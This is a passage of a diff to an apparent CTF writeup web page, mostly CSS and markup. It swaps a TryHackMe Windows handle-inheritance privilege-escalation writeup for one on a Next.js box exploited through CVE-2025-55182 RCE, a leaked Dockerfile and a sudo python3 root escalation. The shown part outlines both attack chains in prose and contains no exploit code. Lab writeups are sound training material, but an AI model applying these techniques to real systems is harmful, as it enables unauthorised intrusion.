@@ -3,13 +3,16 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>SQ4: Hand-Me-Down — THM Sidequests 2026 Writeup</title>
-<meta name="description" content="TryHackMe Sidequests 2026 writeup: mine a Windows crash dump for the user flag, flip a debug-log switch, inherit a SYSTEM process handle from a Windows service tray, duplicate it with PROCESS_ALL_ACCESS, and inject a remote thread to read the root flag.">
+<title>Corp Website — TryHackMe Writeup | Remote Coders</title>
+<meta name="description" content="Corp Website (lafb2026-e7) TryHackMe writeup — Love At First Breach 2026: CVE-2025-55182 React2Shell unauthenticated RCE, Dockerfile leak, and sudo python3 privilege escalation to root.">
 <meta name="theme-color" content="#f2f1ee" media="(prefers-color-scheme: light)">
 <meta name="theme-color" content="#0b0b0c" media="(prefers-color-scheme: dark)">
-<link rel="icon" href="https://cdn-images.tryhackme.com/room-icons/66704dd0e54a1f39bff7b1a1-1795776622729">
+<meta property="og:title" content="Corp Website — TryHackMe Writeup">
+<meta property="og:description" content="Full recon-to-root walkthrough for Corp Website (lafb2026-e7): Next.js / React Server Components CVE-2025-55182 (React2Shell) RCE, Dockerfile disclosure, and sudo python3 privilege escalation.">
+<meta property="og:image" content="https://cdn-images.tryhackme.com/room-icons/5ed5961c6276df568891c3ea-1770943420374">
+<link rel="icon" href="https://cdn-images.tryhackme.com/room-icons/5ed5961c6276df568891c3ea-1770943420374">
 <script>
-(function(){ try{ var t=localStorage.getItem('aoc-theme'); if(t==='light'||t==='dark') document.documentElement.dataset.theme=t; }catch(e){} })();
+(function(){ try{ var t=localStorage.getItem('rc-theme'); if(t==='light'||t==='dark') document.documentElement.dataset.theme=t; }catch(e){} })();
 </script>
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
@@ -21,7 +24,7 @@
   --line:#10101429; --line-strong:#10101466;
   --accent:#2d81ff; --accent-ink:#1659c4;
   --invert-bg:#101014; --invert-fg:#f2f1ee;
-  --app:#12a58a; --app-ink:#0a7563;
+  --app:#ff4d6d; --app-ink:#d61f3c;
   --font-display:"Archivo",system-ui,sans-serif;
   --font-body:"Inter",system-ui,sans-serif;
   --font-mono:"Geist Mono",ui-monospace,SFMono-Regular,Menlo,monospace;
@@ -33,7 +36,7 @@
   --line:#f2f1ee26; --line-strong:#f2f1ee66;
   --accent:#2d81ff; --accent-ink:#74aaff;
   --invert-bg:#fff; --invert-fg:#0b0b0c;
-  --app:#12a58a; --app-ink:#3fd6b8;
+  --app:#ff4d6d; --app-ink:#ff7587;
   color-scheme:dark;
 }
 @media (prefers-color-scheme:dark){
@@ -43,7 +46,7 @@
     --line:#f2f1ee26; --line-strong:#f2f1ee66;
     --accent:#2d81ff; --accent-ink:#74aaff;
     --invert-bg:#fff; --invert-fg:#0b0b0c;
-    --app:#12a58a; --app-ink:#3fd6b8;
+    --app:#ff4d6d; --app-ink:#ff7587;
     color-scheme:dark;
   }
 }
@@ -63,6 +66,7 @@ img,svg{display:block}a{color:inherit}
 [data-reveal].in{opacity:1;transform:none}
 @media (prefers-reduced-motion:reduce){[data-reveal]{opacity:1;transform:none;transition:none}html{scroll-behavior:auto}}
 
+/* Sticky Top Nav */
 .hdr{position:sticky;top:0;z-index:50;width:100%;border-bottom:1px solid var(--line);background:color-mix(in srgb,var(--bg) 95%,transparent);backdrop-filter:blur(6px);-webkit-backdrop-filter:blur(6px)}
 .hdr-in{display:flex;min-height:48px;align-items:stretch;justify-content:space-between}
 .hdr-left{display:flex;min-width:0;align-items:stretch}
@@ -81,11 +85,11 @@ img,svg{display:block}a{color:inherit}
 .iconcell{display:flex;width:48px;align-items:center;justify-content:center;border:0;border-left:1px solid var(--line);color:var(--muted);background:none;cursor:pointer;text-decoration:none;transition:background-color .12s,color .12s}
 .iconcell:hover{background:var(--invert-bg);color:var(--invert-fg)}
 .iconcell svg{width:16px;height:16px}
-.cell-mobile{display:flex}@media(min-width:768px){.cell-mobile{display:none}}
 .cell-burger{display:flex}@media(min-width:1024px){.cell-burger{display:none}}
 .cell-burger.open{background:var(--invert-bg);color:var(--invert-fg)}
 .hdr-cta{height:100%;padding:8px 20px;border:0;border-left:1px solid var(--line)}
 
+/* Buttons */
 .btn{display:inline-flex;width:fit-content;align-items:center;justify-content:center;gap:8px;border-radius:0;font-family:var(--font-mono);font-size:11px;font-weight:700;line-height:1;letter-spacing:.12em;text-transform:uppercase;white-space:nowrap;text-decoration:none;cursor:pointer;transition:opacity .15s,background-color .15s,color .15s,border-color .15s}
 .btn svg{width:16px;height:16px;flex:none}
 .btn-primary{height:48px;padding:0 24px;border:1px solid transparent;background:var(--invert-bg);color:var(--invert-fg)}
@@ -93,6 +97,7 @@ img,svg{display:block}a{color:inherit}
 .btn-outline{height:48px;padding:0 24px;border:1px solid var(--line-strong);background:var(--bg);color:var(--ink)}
 .btn-outline:hover{background:var(--invert-bg);color:var(--invert-fg);border-color:transparent}
 
+/* Mobile drawer */
 .mmenu{position:fixed;left:0;right:0;top:49px;bottom:0;z-index:45;background:var(--bg);display:none;flex-direction:column;overflow-y:auto}
 .mmenu.open{display:flex}
 .mmenu nav{padding:10px 0}
@@ -101,6 +106,7 @@ img,svg{display:block}a{color:inherit}
 .mmenu-spacer{flex:1}
 .mmenu-cta{display:flex;height:48px;align-items:center;justify-content:center;background:var(--invert-bg);color:var(--invert-fg);font-family:var(--font-mono);font-size:11px;font-weight:700;letter-spacing:.15em;text-transform:uppercase;text-decoration:none}
 
+/* Frame, ticks, sticky eyebrows */
 section{position:relative}
 .section-rule{position:absolute;left:0;right:0;top:0;height:1px;background:var(--line)}
 .frame{position:relative;margin:0 auto;max-width:1280px;border-left:1px solid var(--line);border-right:1px solid var(--line)}
@@ -116,12 +122,13 @@ section{position:relative}
 .eyebrow-in{display:flex;align-items:center;justify-content:space-between;gap:16px;padding:12px 24px}@media(min-width:768px){.eyebrow-in{padding:12px 40px}}
 .eyebrow .rhs{display:none}@media(min-width:640px){.eyebrow .rhs{display:block}}
 
+/* Centered Hero */
 .hero-center{position:relative;overflow:hidden;display:flex;flex-direction:column;align-items:center;text-align:center;padding:56px 24px}@media(min-width:768px){.hero-center{padding:80px 40px}}
 .hero-center>*:not(.hero-banner){position:relative;z-index:1}
 .hero-banner{position:absolute;inset:0;z-index:0;pointer-events:none;overflow:hidden}
-.hero-banner img{width:100%;height:100%;object-fit:cover;object-position:center 28%;opacity:.32;filter:saturate(1.08) contrast(1.04);transform:scale(1.02)}
-:root[data-theme="dark"] .hero-banner img{opacity:.42}
-@media (prefers-color-scheme:dark){:root:not([data-theme="light"]) .hero-banner img{opacity:.42}}
+.hero-banner img{width:100%;height:100%;object-fit:cover;object-position:center 28%;opacity:.26;filter:saturate(1.08) contrast(1.04);transform:scale(1.02)}
+:root[data-theme="dark"] .hero-banner img{opacity:.34}
+@media (prefers-color-scheme:dark){:root:not([data-theme="light"]) .hero-banner img{opacity:.34}}
 .hero-banner::after{content:"";position:absolute;inset:0;background:radial-gradient(ellipse 68% 52% at 50% 24%,color-mix(in srgb,var(--bg) 18%,transparent) 0%,color-mix(in srgb,var(--bg) 68%,transparent) 62%,var(--bg) 100%),linear-gradient(to bottom,color-mix(in srgb,var(--bg) 32%,transparent) 0%,color-mix(in srgb,var(--bg) 72%,transparent) 52%,var(--bg) 96%)}
 .app-badge{display:flex;flex-direction:column;align-items:center;gap:20px;margin-bottom:24px}
 .app-icon{width:96px;height:96px;border-radius:0;object-fit:contain;filter:drop-shadow(0 12px 28px rgba(0,0,0,.38)) drop-shadow(0 0 24px color-mix(in srgb,var(--app) 28%,transparent));border:0}@media(min-width:768px){.app-icon{width:112px;height:112px}}
@@ -134,12 +141,11 @@ section{position:relative}
 @media(min-width:640px){.hero-center h1{font-size:48px}}
 @media(min-width:768px){.hero-center h1{font-size:60px}}
 @media(min-width:1024px){.hero-center h1{font-size:72px}}
-.hero-sub{margin-top:24px;max-width:576px;font-size:18px;line-height:1.65;color:var(--muted)}
+.hero-sub{margin-top:24px;max-width:620px;font-size:18px;line-height:1.65;color:var(--muted)}
 
 .hero-actions{margin-top:32px;display:flex;flex-direction:column;align-items:center;gap:20px;width:100%}
 .btnrow{display:flex;flex-wrap:wrap;justify-content:center;gap:12px;width:100%}
 @media(max-width:639px){.btnrow .btn{width:100%}}
-
 .share{display:grid;grid-template-columns:1fr 1fr;gap:1px;border:1px solid var(--line);background:var(--line)}
 @media(min-width:640px){.share{display:flex;width:fit-content}}
 .share-label{display:flex;height:36px;align-items:center;justify-content:center;background:var(--bg);padding:0 12px;color:var(--faint)}
@@ -147,16 +153,18 @@ section{position:relative}
 .btn-share:hover{background:var(--invert-bg);color:var(--invert-fg)}
 .btn-share svg{width:14px;height:14px}
 
+/* Hero Showcase Figure */
 .showcase{border-top:1px solid var(--line)}
 .showcase-bar{display:flex;align-items:center;justify-content:space-between;gap:16px;border-bottom:1px solid var(--line);padding:8px 24px}@media(min-width:768px){.showcase-bar{padding:8px 40px}}
 .showcase-stage{position:relative;background:var(--bg-sunken);padding:28px 24px}@media(min-width:768px){.showcase-stage{padding:48px 40px}}
 .pipeline-box{max-width:960px;margin:0 auto;border:1px solid var(--line);background:var(--bg);padding:28px}@media(min-width:768px){.pipeline-box{padding:36px}}
 .pipeline-grid{display:grid;gap:1px;background:var(--line);border:1px solid var(--line);margin-top:20px}
-@media(min-width:768px){.pipeline-grid{grid-template-columns:repeat(5,1fr)}}
+@media(min-width:768px){.pipeline-grid{grid-template-columns:repeat(4,1fr)}}
 .pcell{background:var(--bg);padding:18px}
-.pcell .v{margin-top:8px;font-family:var(--font-display);font-weight:600;font-size:21px;letter-spacing:-.02em;color:var(--ink-strong)}
+.pcell .v{margin-top:8px;font-family:var(--font-display);font-weight:600;font-size:24px;letter-spacing:-.02em;color:var(--ink-strong)}
 .pcell p{margin-top:6px;font-size:13px;color:var(--muted);line-height:1.5}
 
+/* Section headers & grids */
 .sec-head{padding:56px 24px}@media(min-width:768px){.sec-head{padding:80px 40px}}
 .sec-head h2{max-width:768px;font-family:var(--font-display);font-weight:500;font-size:38px;line-height:1.02;letter-spacing:-.035em;color:var(--ink-strong)}
 @media(min-width:640px){.sec-head h2{font-size:48px}}
@@ -168,33 +176,49 @@ section{position:relative}
 .gcard h3{margin-top:24px;font-family:var(--font-display);font-weight:500;font-size:24px;letter-spacing:-.02em;color:var(--ink-strong)}
 .gcard p{margin-top:8px;color:var(--muted);line-height:1.65;font-size:15px}
 
+/* Walkthrough cards */
 .walk-grid{display:grid;gap:1px;background:var(--line);border-top:1px solid var(--line)}
 @media(min-width:1024px){.walk-grid{grid-template-columns:repeat(2,1fr)}}
-.wcard{background:var(--bg);padding:28px 24px}@media(min-width:768px){.wcard{padding:36px 40px}}
+.wcard{background:var(--bg);padding:28px 24px;min-width:0}@media(min-width:768px){.wcard{padding:36px 40px}}
+.wcard.full{grid-column:1 / -1}
 .wcard-head{display:flex;align-items:center;justify-content:space-between;gap:16px;margin-bottom:16px}
 .wcard h3{font-family:var(--font-display);font-weight:500;font-size:26px;letter-spacing:-.025em;color:var(--ink-strong);margin-bottom:10px}
 .wcard p{color:var(--muted);line-height:1.7;font-size:15px}
+.wcard p+p{margin-top:10px}
 .wcard strong{color:var(--ink)}
+.wcard ul,.wcard ol{margin:12px 0 0 20px;color:var(--muted);display:flex;flex-direction:column;gap:7px;font-size:15px;line-height:1.6}
+.wcard hr{border:0;border-top:1px solid var(--line);margin:24px 0}
+.wcard pre{margin-top:14px;padding:14px 16px;border:1px solid var(--line);background:var(--bg-sunken);font-family:var(--font-mono);font-size:12.5px;line-height:1.65;color:var(--ink);overflow-x:auto}
+.wcard code,td code{font-family:var(--font-mono);font-size:.88em;background:var(--bg-sunken);border:1px solid var(--line);padding:1px 5px;color:var(--ink)}
+.wcard pre code{border:0;background:transparent;padding:0}
+.wcard blockquote{margin:14px 0 0;padding:14px 18px;border:1px solid var(--line);border-left:3px solid var(--app);background:var(--bg-sunken);color:var(--ink);font-size:15px;line-height:1.65}
 .inline-code{font-family:var(--font-mono);font-size:.88em;background:var(--bg-sunken);border:1px solid var(--line);padding:1px 5px;color:var(--ink)}
 
+/* Code blocks */
 .codeblock{border-top:1px solid var(--line);background:var(--bg-sunken)}
 .codebar{display:flex;align-items:center;justify-content:space-between;gap:16px;border-bottom:1px solid var(--line);padding:10px 24px}@media(min-width:768px){.codebar{padding:10px 40px}}
-.copy-btn{border:1px solid var(--line);background:var(--bg);color:var(--muted);font-family:var(--font-mono);font-size:10px;font-weight:700;letter-spacing:.12em;text-transform:uppercase;padding:7px 10px;cursor:pointer}
+.copy-btn{border:1px solid var(--line);background:var(--bg);color:var(--muted);font-family:var(--font-mono);font-size:10px;font-weight:700;letter-spacing:.12em;text-transform:uppercase;padding:7px 10px;cursor:pointer;white-space:nowrap}
 .copy-btn:hover{background:var(--invert-bg);color:var(--invert-fg)}
 .codeblock pre{overflow-x:auto;padding:24px;font-family:var(--font-mono);font-size:13px;line-height:1.75;color:var(--ink)}@media(min-width:768px){.codeblock pre{padding:24px 40px}}
 .prompt{color:var(--app-ink);user-select:none}
-.cmt{color:var(--faint)}
+pre .cmt{color:var(--faint)}
+pre .ok{color:var(--app-ink);font-weight:700}
 
+/* Tables */
 .table-wrap{border-top:1px solid var(--line);overflow-x:auto;background:var(--bg)}
 table{width:100%;border-collapse:collapse;font-size:14px}
 th,td{padding:14px 24px;text-align:left;border-bottom:1px solid var(--line);vertical-align:top}@media(min-width:768px){th,td{padding:14px 40px}}
 th{font-family:var(--font-mono);font-size:10px;font-weight:700;letter-spacing:.14em;text-transform:uppercase;color:var(--faint);background:var(--bg-sunken)}
-td{color:var(--muted)}td strong{color:var(--ink)}td code{font-family:var(--font-mono);font-size:.85em;background:var(--bg-sunken);border:1px solid var(--line);padding:1px 5px;color:var(--ink)}
+td{color:var(--muted)}td strong{color:var(--ink)}
 tr:last-child td{border-bottom:0}
-.tag-cell{font-family:var(--font-mono);font-size:10px;font-weight:700;letter-spacing:.1em;text-transform:uppercase;padding:3px 7px;border:1px solid var(--line);display:inline-block}
-.tag-cell.ok{color:var(--app-ink);border-color:color-mix(in srgb,var(--app) 45%,transparent);background:color-mix(in srgb,var(--app) 10%,transparent)}
-.tag-cell.warn{color:var(--accent-ink);border-color:color-mix(in srgb,var(--accent) 45%,transparent);background:color-mix(in srgb,var(--accent) 10%,transparent)}
+.wcard .table-wrap{border:1px solid var(--line);margin-top:14px}
+.wcard th,.wcard td{padding:10px 14px}
 
+.callout{margin-top:16px;border:1px solid var(--line);border-left:2px solid var(--app);background:color-mix(in srgb,var(--app) 7%,var(--bg));padding:18px}
+.callout .hud{color:var(--app-ink)}
+.callout p{margin-top:8px;font-size:15px}
+
+/* Split CTA + answers grid */
 .split-cta{display:grid;gap:1px;background:var(--line)}
 @media(min-width:1024px){.split-cta{grid-template-columns:minmax(0,7fr) minmax(0,4fr)}}
 .split-panel{background:var(--bg);padding:24px;display:flex;flex-direction:column}@media(min-width:768px){.split-panel{padding:40px}}
@@ -206,7 +230,7 @@ tr:last-child td{border-bottom:0}
 
 .flag-box{background:var(--invert-bg);color:var(--invert-fg);padding:24px;display:flex;flex-direction:column;justify-content:center}@media(min-width:768px){.flag-box{padding:40px}}
 .flag-box .hud{color:color-mix(in srgb,var(--invert-fg) 58%,transparent)}
-.flag-val{margin-top:14px;font-family:var(--font-mono);font-size:clamp(14px,1.9vw,20px);font-weight:700;line-height:1.5;word-break:break-all}
+.flag-val{margin-top:14px;font-family:var(--font-mono);font-size:clamp(16px,2.2vw,22px);font-weight:700;line-height:1.35;word-break:break-all}
 .flag-box .btn{margin-top:22px;width:100%;height:48px;background:var(--app);color:#000;border:0}
 .flag-box .btn:hover{opacity:.85}
 
@@ -216,8 +240,9 @@ tr:last-child td{border-bottom:0}
 .acard{background:var(--bg);padding:24px;display:flex;flex-direction:column;justify-content:space-between;gap:16px}
 .acard-q{font-size:15px;color:var(--muted);line-height:1.55;margin-top:10px}
 .acard-a{display:flex;align-items:center;justify-content:space-between;gap:12px;border-top:1px solid var(--line);padding-top:14px}
-.acard-val{font-family:var(--font-mono);font-size:13px;font-weight:700;color:var(--app-ink);word-break:break-word}
+.acard-val{font-family:var(--font-mono);font-size:14px;font-weight:700;color:var(--app-ink);word-break:break-word}
 
+/* Footer */
 footer{border-top:1px solid var(--line)}
 .fbottom{display:flex;flex-direction:column;gap:8px;padding:20px 24px}@media(min-width:768px){.fbottom{flex-direction:row;align-items:center;justify-content:space-between;padding:20px 40px}}
 </style>
@@ -228,27 +253,25 @@ footer{border-top:1px solid var(--line)}
 <header class="hdr">
   <div class="hdr-in">
     <div class="hdr-left">
-      <a class="brand-cell" href="aocsidequest2026.html" aria-label="Sidequests 2026 Hub">
-        <img src="https://cdn-images.tryhackme.com/room-icons/66704dd0e54a1f39bff7b1a1-1795776622729" alt="TryHackMe Sidequests 2026 SQ4 icon">
-        <span class="hud">Sidequests 2026 · SQ4</span>
+      <a class="brand-cell" href="#top" aria-label="Corp Website writeup">
+        <img src="https://cdn-images.tryhackme.com/room-icons/5ed5961c6276df568891c3ea-1770943420374" alt="TryHackMe Corp Website room icon">
+        <span class="hud">THM · Corp Website</span>
       </a>
       <nav class="mainnav" aria-label="Main">
         <ul>
-          <li><a class="navlink" href="aocsidequest2026.html"><span>Sidequests Hub</span></a></li>
-          <li><a class="navlink" href="tryhackme.html"><span>THM Walkthroughs</span></a></li>
-          <li><a class="navlink" href="CTFs.html"><span>CTFs</span></a></li>
-          <li><a class="navlink" href="#highlights"><span>Concepts</span></a></li>
+          <li><a class="navlink" href="#top"><span>Overview</span></a></li>
+          <li><a class="navlink" href="#concepts"><span>Concepts</span></a></li>
           <li><a class="navlink" href="#walkthrough"><span>Walkthrough</span></a></li>
-          <li><a class="navlink" href="#chain"><span>Exploit Chain</span></a></li>
-          <li class="sep"><a class="navlink active" href="#answers"><span>Flags</span></a></li>
+          <li><a class="navlink" href="#commands"><span>Commands</span></a></li>
+          <li class="sep"><a class="navlink active" href="#answers"><span>Flags &amp; Takeaways</span></a></li>
         </ul>
       </nav>
     </div>
     <div class="hdr-right">
       <div class="right-cluster">
-          <a class="btn btn-primary hdr-cta" href="https://tryhackme.com/room/sq4-hand-me-down-t18" target="_blank" rel="noopener">Launch Room</a>
-        </div>
-        <button class="iconcell theme-btn" aria-label="Toggle color theme"></button>
+        <a class="btn btn-primary hdr-cta" href="https://tryhackme.com/room/lafb2026e7" target="_blank" rel="noopener">Launch Room</a>
+      </div>
+      <button class="iconcell theme-btn" aria-label="Toggle color theme"></button>
       <button class="iconcell cell-burger" id="menuBtn" aria-label="Open main menu" aria-expanded="false">
         <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" aria-hidden="true"><path d="M4 5h16"/><path d="M4 12h16"/><path d="M4 19h16"/></svg>
       </button>
@@ -258,16 +281,15 @@ footer{border-top:1px solid var(--line)}
 
 <div class="mmenu" id="mmenu" hidden>
   <nav aria-label="Mobile">
-    <a class="mlink" href="aocsidequest2026.html">Sidequests Hub</a>
-    <a class="mlink" href="tryhackme.html">THM Walkthroughs</a>
-    <a class="mlink" href="CTFs.html">CTFs</a>
-    <a class="mlink" href="#highlights">Concepts</a>
+    <a class="mlink" href="#top">Overview</a>
+    <a class="mlink" href="#concepts">Concepts</a>
     <a class="mlink" href="#walkthrough">Walkthrough</a>
-    <a class="mlink" href="#chain">Exploit Chain</a>
-    <a class="mlink" href="#answers"><span class="chip">Flags</span></a>
+    <a class="mlink" href="#commands">Commands</a>
+    <a class="mlink" href="../tryhackme.html">All THM Writeups</a>
+    <a class="mlink" href="#answers"><span class="chip">Flags &amp; Takeaways</span></a>
   </nav>
   <div class="mmenu-spacer"></div>
-  <a class="mmenu-cta" href="https://tryhackme.com/room/sq4-hand-me-down-t18" target="_blank" rel="noopener">Launch TryHackMe Room</a>
+  <a class="mmenu-cta" href="https://tryhackme.com/room/lafb2026e7" target="_blank" rel="noopener">Launch TryHackMe Room</a>
 </div>
 
 <main id="main">
@@ -278,26 +300,26 @@ footer{border-top:1px solid var(--line)}
       <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
       <div class="eyebrow">
         <div class="eyebrow-in">
-          <p class="hud muted"><span class="faint">01</span><span class="faint" aria-hidden="true"> / </span>Hand-Me-Down</p>
-          <p class="hud faint rhs">TryHackMe Sidequests 2026 · SQ4 Writeup</p>
+          <p class="hud muted"><span class="faint">01</span><span class="faint" aria-hidden="true"> / </span>Love At First Breach 2026 · lafb2026-e7</p>
+          <p class="hud faint rhs">TryHackMe · Corp Website Writeup</p>
         </div>
       </div>
 
       <div class="hero-center">
         <div class="hero-banner" aria-hidden="true">
-          <img src="https://cdn-images.tryhackme.com/room-icons/62ff64c3c859dc0042b2b9f6-1795714618181" alt="" loading="eager" decoding="async" referrerpolicy="no-referrer">
+          <img src="https://cdn-images.tryhackme.com/room-icons/5ed5961c6276df568891c3ea-1770943420374" alt="" loading="eager" decoding="async" referrerpolicy="no-referrer">
         </div>
         <div class="app-badge" data-reveal>
-          <img class="app-icon" src="https://cdn-images.tryhackme.com/room-icons/66704dd0e54a1f39bff7b1a1-1795776622729" alt="TryHackMe Sidequests 2026 SQ4 Room Logo" loading="eager" decoding="async" referrerpolicy="no-referrer">
+          <img class="app-icon" src="https://cdn-images.tryhackme.com/room-icons/5ed5961c6276df568891c3ea-1770943420374" alt="TryHackMe Corp Website Room Icon" loading="eager" decoding="async" referrerpolicy="no-referrer">
           <div class="app-name-row">
-            <span class="num-pill">SQ4</span>
-            <span class="app-wordmark">Hand-Me-<span>Down</span></span>
+            <span class="num-pill">LAFB2026</span>
+            <span class="app-wordmark">Corp <span>Website</span></span>
           </div>
         </div>
 
-        <h1 data-reveal>A SYSTEM handle, <span class="app-hl">handed down</span>.</h1>
+        <h1 data-reveal>React2Shell <span class="app-hl">RCE to Root</span>.</h1>
         <p class="hero-sub" data-reveal>
-          Sheriff Hashley has a jumpbox nobody can get into and a contractor nobody can reach — but the Device Health service does the hard part for you. It inherits its own SYSTEM process handle to a low-privilege tray, and that handle is all you need.
+          Romance &amp; Co — a corporate site built on Next.js and React Server Components. Exploit CVE-2025-55182 for unauthenticated RCE, leak the Dockerfile, and escalate via <span class="inline-code">sudo python3</span>.
         </p>
 
         <div class="hero-actions" data-reveal>
@@ -306,31 +328,31 @@ footer{border-top:1px solid var(--line)}
               <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 17V3"/><path d="m6 11 6 6 6-6"/><path d="M19 21H5"/></svg>
               Read Walkthrough
             </a>
-            <button class="btn btn-outline copy-flag" type="button" data-flag-index="0">
+            <button class="btn btn-outline copy-flag" type="button">
               <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
-              <span>Copy First Flag</span>
+              <span>Copy User Flag</span>
             </button>
-            <a class="btn btn-outline" href="https://tryhackme.com/room/sq4-hand-me-down-t18" target="_blank" rel="noopener">
+            <a class="btn btn-outline" href="https://tryhackme.com/room/lafb2026e7" target="_blank" rel="noopener">
               <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M7 7h10v10"/><path d="M7 17 17 7"/></svg>
               TryHackMe Room
             </a>
           </div>
-          <p class="hud faint">Crash Dump Secrets &middot; Debug Switch &middot; Handle Inheritance &middot; Handle Duplication &middot; SYSTEM</p>
+          <p class="hud faint">lafb2026-e7 · Medium · Next.js / RSC · CVE-2025-55182 · Dockerfile Leak · sudo python3</p>
           <div class="share">
             <span class="hud share-label">Share</span>
             <button class="btn btn-share" id="copyRoomBtn" type="button">
               <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
               <span id="copyRoomLabel" aria-live="polite">Copy room link</span>
             </button>
-            <a class="btn btn-share" href="https://tryhackme.com/room/sq4-hand-me-down-t18" target="_blank" rel="noopener">THM</a>
+            <a class="btn btn-share" href="https://tryhackme.com/room/lafb2026e7" target="_blank" rel="noopener">THM</a>
           </div>
         </div>
       </div>
 
       <figure class="showcase">
         <div class="showcase-bar">
-          <figcaption class="hud faint">Timberline Device Health &middot; Attack Summary</figcaption>
-          <p class="hud faint">dump &rarr; handle &rarr; SYSTEM</p>
+          <figcaption class="hud faint">http://&lt;TARGET_IP&gt;:3000 · Full Compromise Path</figcaption>
+          <p class="hud faint">Corp Website · lafb2026-e7</p>
         </div>
         <div class="showcase-stage">
           <span aria-hidden="true" class="tick tick-in-tl"></span>
@@ -338,32 +360,27 @@ footer{border-top:1px solid var(--line)}
           <span aria-hidden="true" class="tick tick-in-bl"></span>
           <span aria-hidden="true" class="tick tick-in-br"></span>
           <div class="pipeline-box">
-            <p class="hud app-hl">Five-Stage Compromise &middot; testuser &rarr; tray handle &rarr; LocalSystem</p>
+            <p class="hud app-hl">Attack Chain · Recon to Root</p>
             <div class="pipeline-grid">
               <div class="pcell">
-                <p class="hud faint">01 &middot; Leak</p>
-                <p class="v">svchost.dmp</p>
-                <p>A crashing config parser leaves the licence key in a readable crash dump.</p>
+                <p class="hud faint">01 · Recon</p>
+                <p class="v">Next.js</p>
+                <p>Identify <span class="inline-code">X-Powered-By: Next.js</span> on port 3000; rule out hidden routes.</p>
               </div>
               <div class="pcell">
-                <p class="hud faint">02 &middot; Trigger</p>
-                <p class="v">TDHADEBUG.log</p>
-                <p>A writable log directory flips the service into debug mode.</p>
+                <p class="hud faint">02 · Foothold</p>
+                <p class="v">React2Shell</p>
+                <p>Exploit CVE-2025-55182 for unauthenticated RCE as <span class="inline-code">daniel</span>.</p>
               </div>
               <div class="pcell">
-                <p class="hud faint">03 &middot; Hand-off</p>
-                <p class="v">ExtStartSession</p>
-                <p>The SYSTEM service passes its own process handle to the tray.</p>
+                <p class="hud faint">03 · Enum</p>
+                <p class="v">Dockerfile</p>
+                <p>Read <span class="inline-code">Dockerfile</span> via RCE to uncover flag paths and <span class="inline-code">sudo</span> rule.</p>
               </div>
               <div class="pcell">
-                <p class="hud faint">04 &middot; Dup</p>
-                <p class="v">DuplicateHandle</p>
-                <p>The tray's handle yields PROCESS_ALL_ACCESS to SYSTEM.</p>
-              </div>
-              <div class="pcell">
-                <p class="hud faint">05 &middot; SYSTEM</p>
-                <p class="v">WinExec</p>
-                <p>Remote thread runs cmd.exe as <code>nt authority\system</code>.</p>
+                <p class="hud faint">04 · PrivEsc</p>
+                <p class="v">Root</p>
+                <p>Abuse <span class="inline-code">NOPASSWD: /usr/bin/python3</span> to spawn root and grab both flags.</p>
               </div>
             </div>
           </div>
@@ -372,52 +389,52 @@ footer{border-top:1px solid var(--line)}
     </div>
   </section>
 
-  <!-- 02 HIGHLIGHTS -->
-  <section id="highlights">
+  <!-- 02 CONCEPTS -->
+  <section id="concepts">
     <span class="section-rule" aria-hidden="true"></span>
     <div class="frame">
       <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
       <div class="eyebrow">
         <div class="eyebrow-in">
-          <p class="hud muted"><span class="faint">02</span><span class="faint" aria-hidden="true"> / </span>Concepts</p>
-          <p class="hud faint rhs">Windows Services, Handles &amp; Process Injection</p>
+          <p class="hud muted"><span class="faint">02</span><span class="faint" aria-hidden="true"> / </span>Concepts &amp; Overview</p>
+          <p class="hud faint rhs">RSC · Build Artifact Disclosure · Sudo Misuse</p>
         </div>
       </div>
 
       <div class="sec-head">
-        <h2 data-reveal>What's <span class="app-hl">inside</span>.</h2>
+        <h2 data-reveal>Key <span class="app-hl">concepts</span> &amp; attack surface.</h2>
       </div>
 
       <ol class="grid-3">
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">01</p></div>
-          <h3>Crash Dumps Remember</h3>
-          <p>A full-memory dump captures strings, environment variables, and secrets that were never meant to leave the service — <code>strings64</code> is often enough.</p>
+          <h3>Next.js &amp; RSC</h3>
+          <p>The target is a seemingly static corporate marketing site for Romance &amp; Co, powered by Next.js and React Server Components (RSC) on port <span class="inline-code">3000</span>.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">02</p></div>
-          <h3>Debug Flags as Attack Surface</h3>
-          <p>A behaviour switch that only checks whether a file exists in a user-writable directory is a privilege boundary you can move with <code>echo</code>.</p>
+          <h3>CVE-2025-55182</h3>
+          <p>Known as <strong>React2Shell</strong> — a critical unauthenticated RCE abusing how RSC handles internal redirects, reflecting Base64-encoded command output.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">03</p></div>
-          <h3>Handles Are Capabilities</h3>
-          <p>Passing a process handle across a privilege boundary delegates every right baked into it. Inheritance is a design decision — and here it is the vulnerability.</p>
+          <h3>No Hidden Endpoints</h3>
+          <p>Directory fuzzing (<span class="inline-code">gobuster</span>), <span class="inline-code">/_next/</span> artifacts, and VHost fuzzing yield nothing — the flaw lives in the framework itself.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">04</p></div>
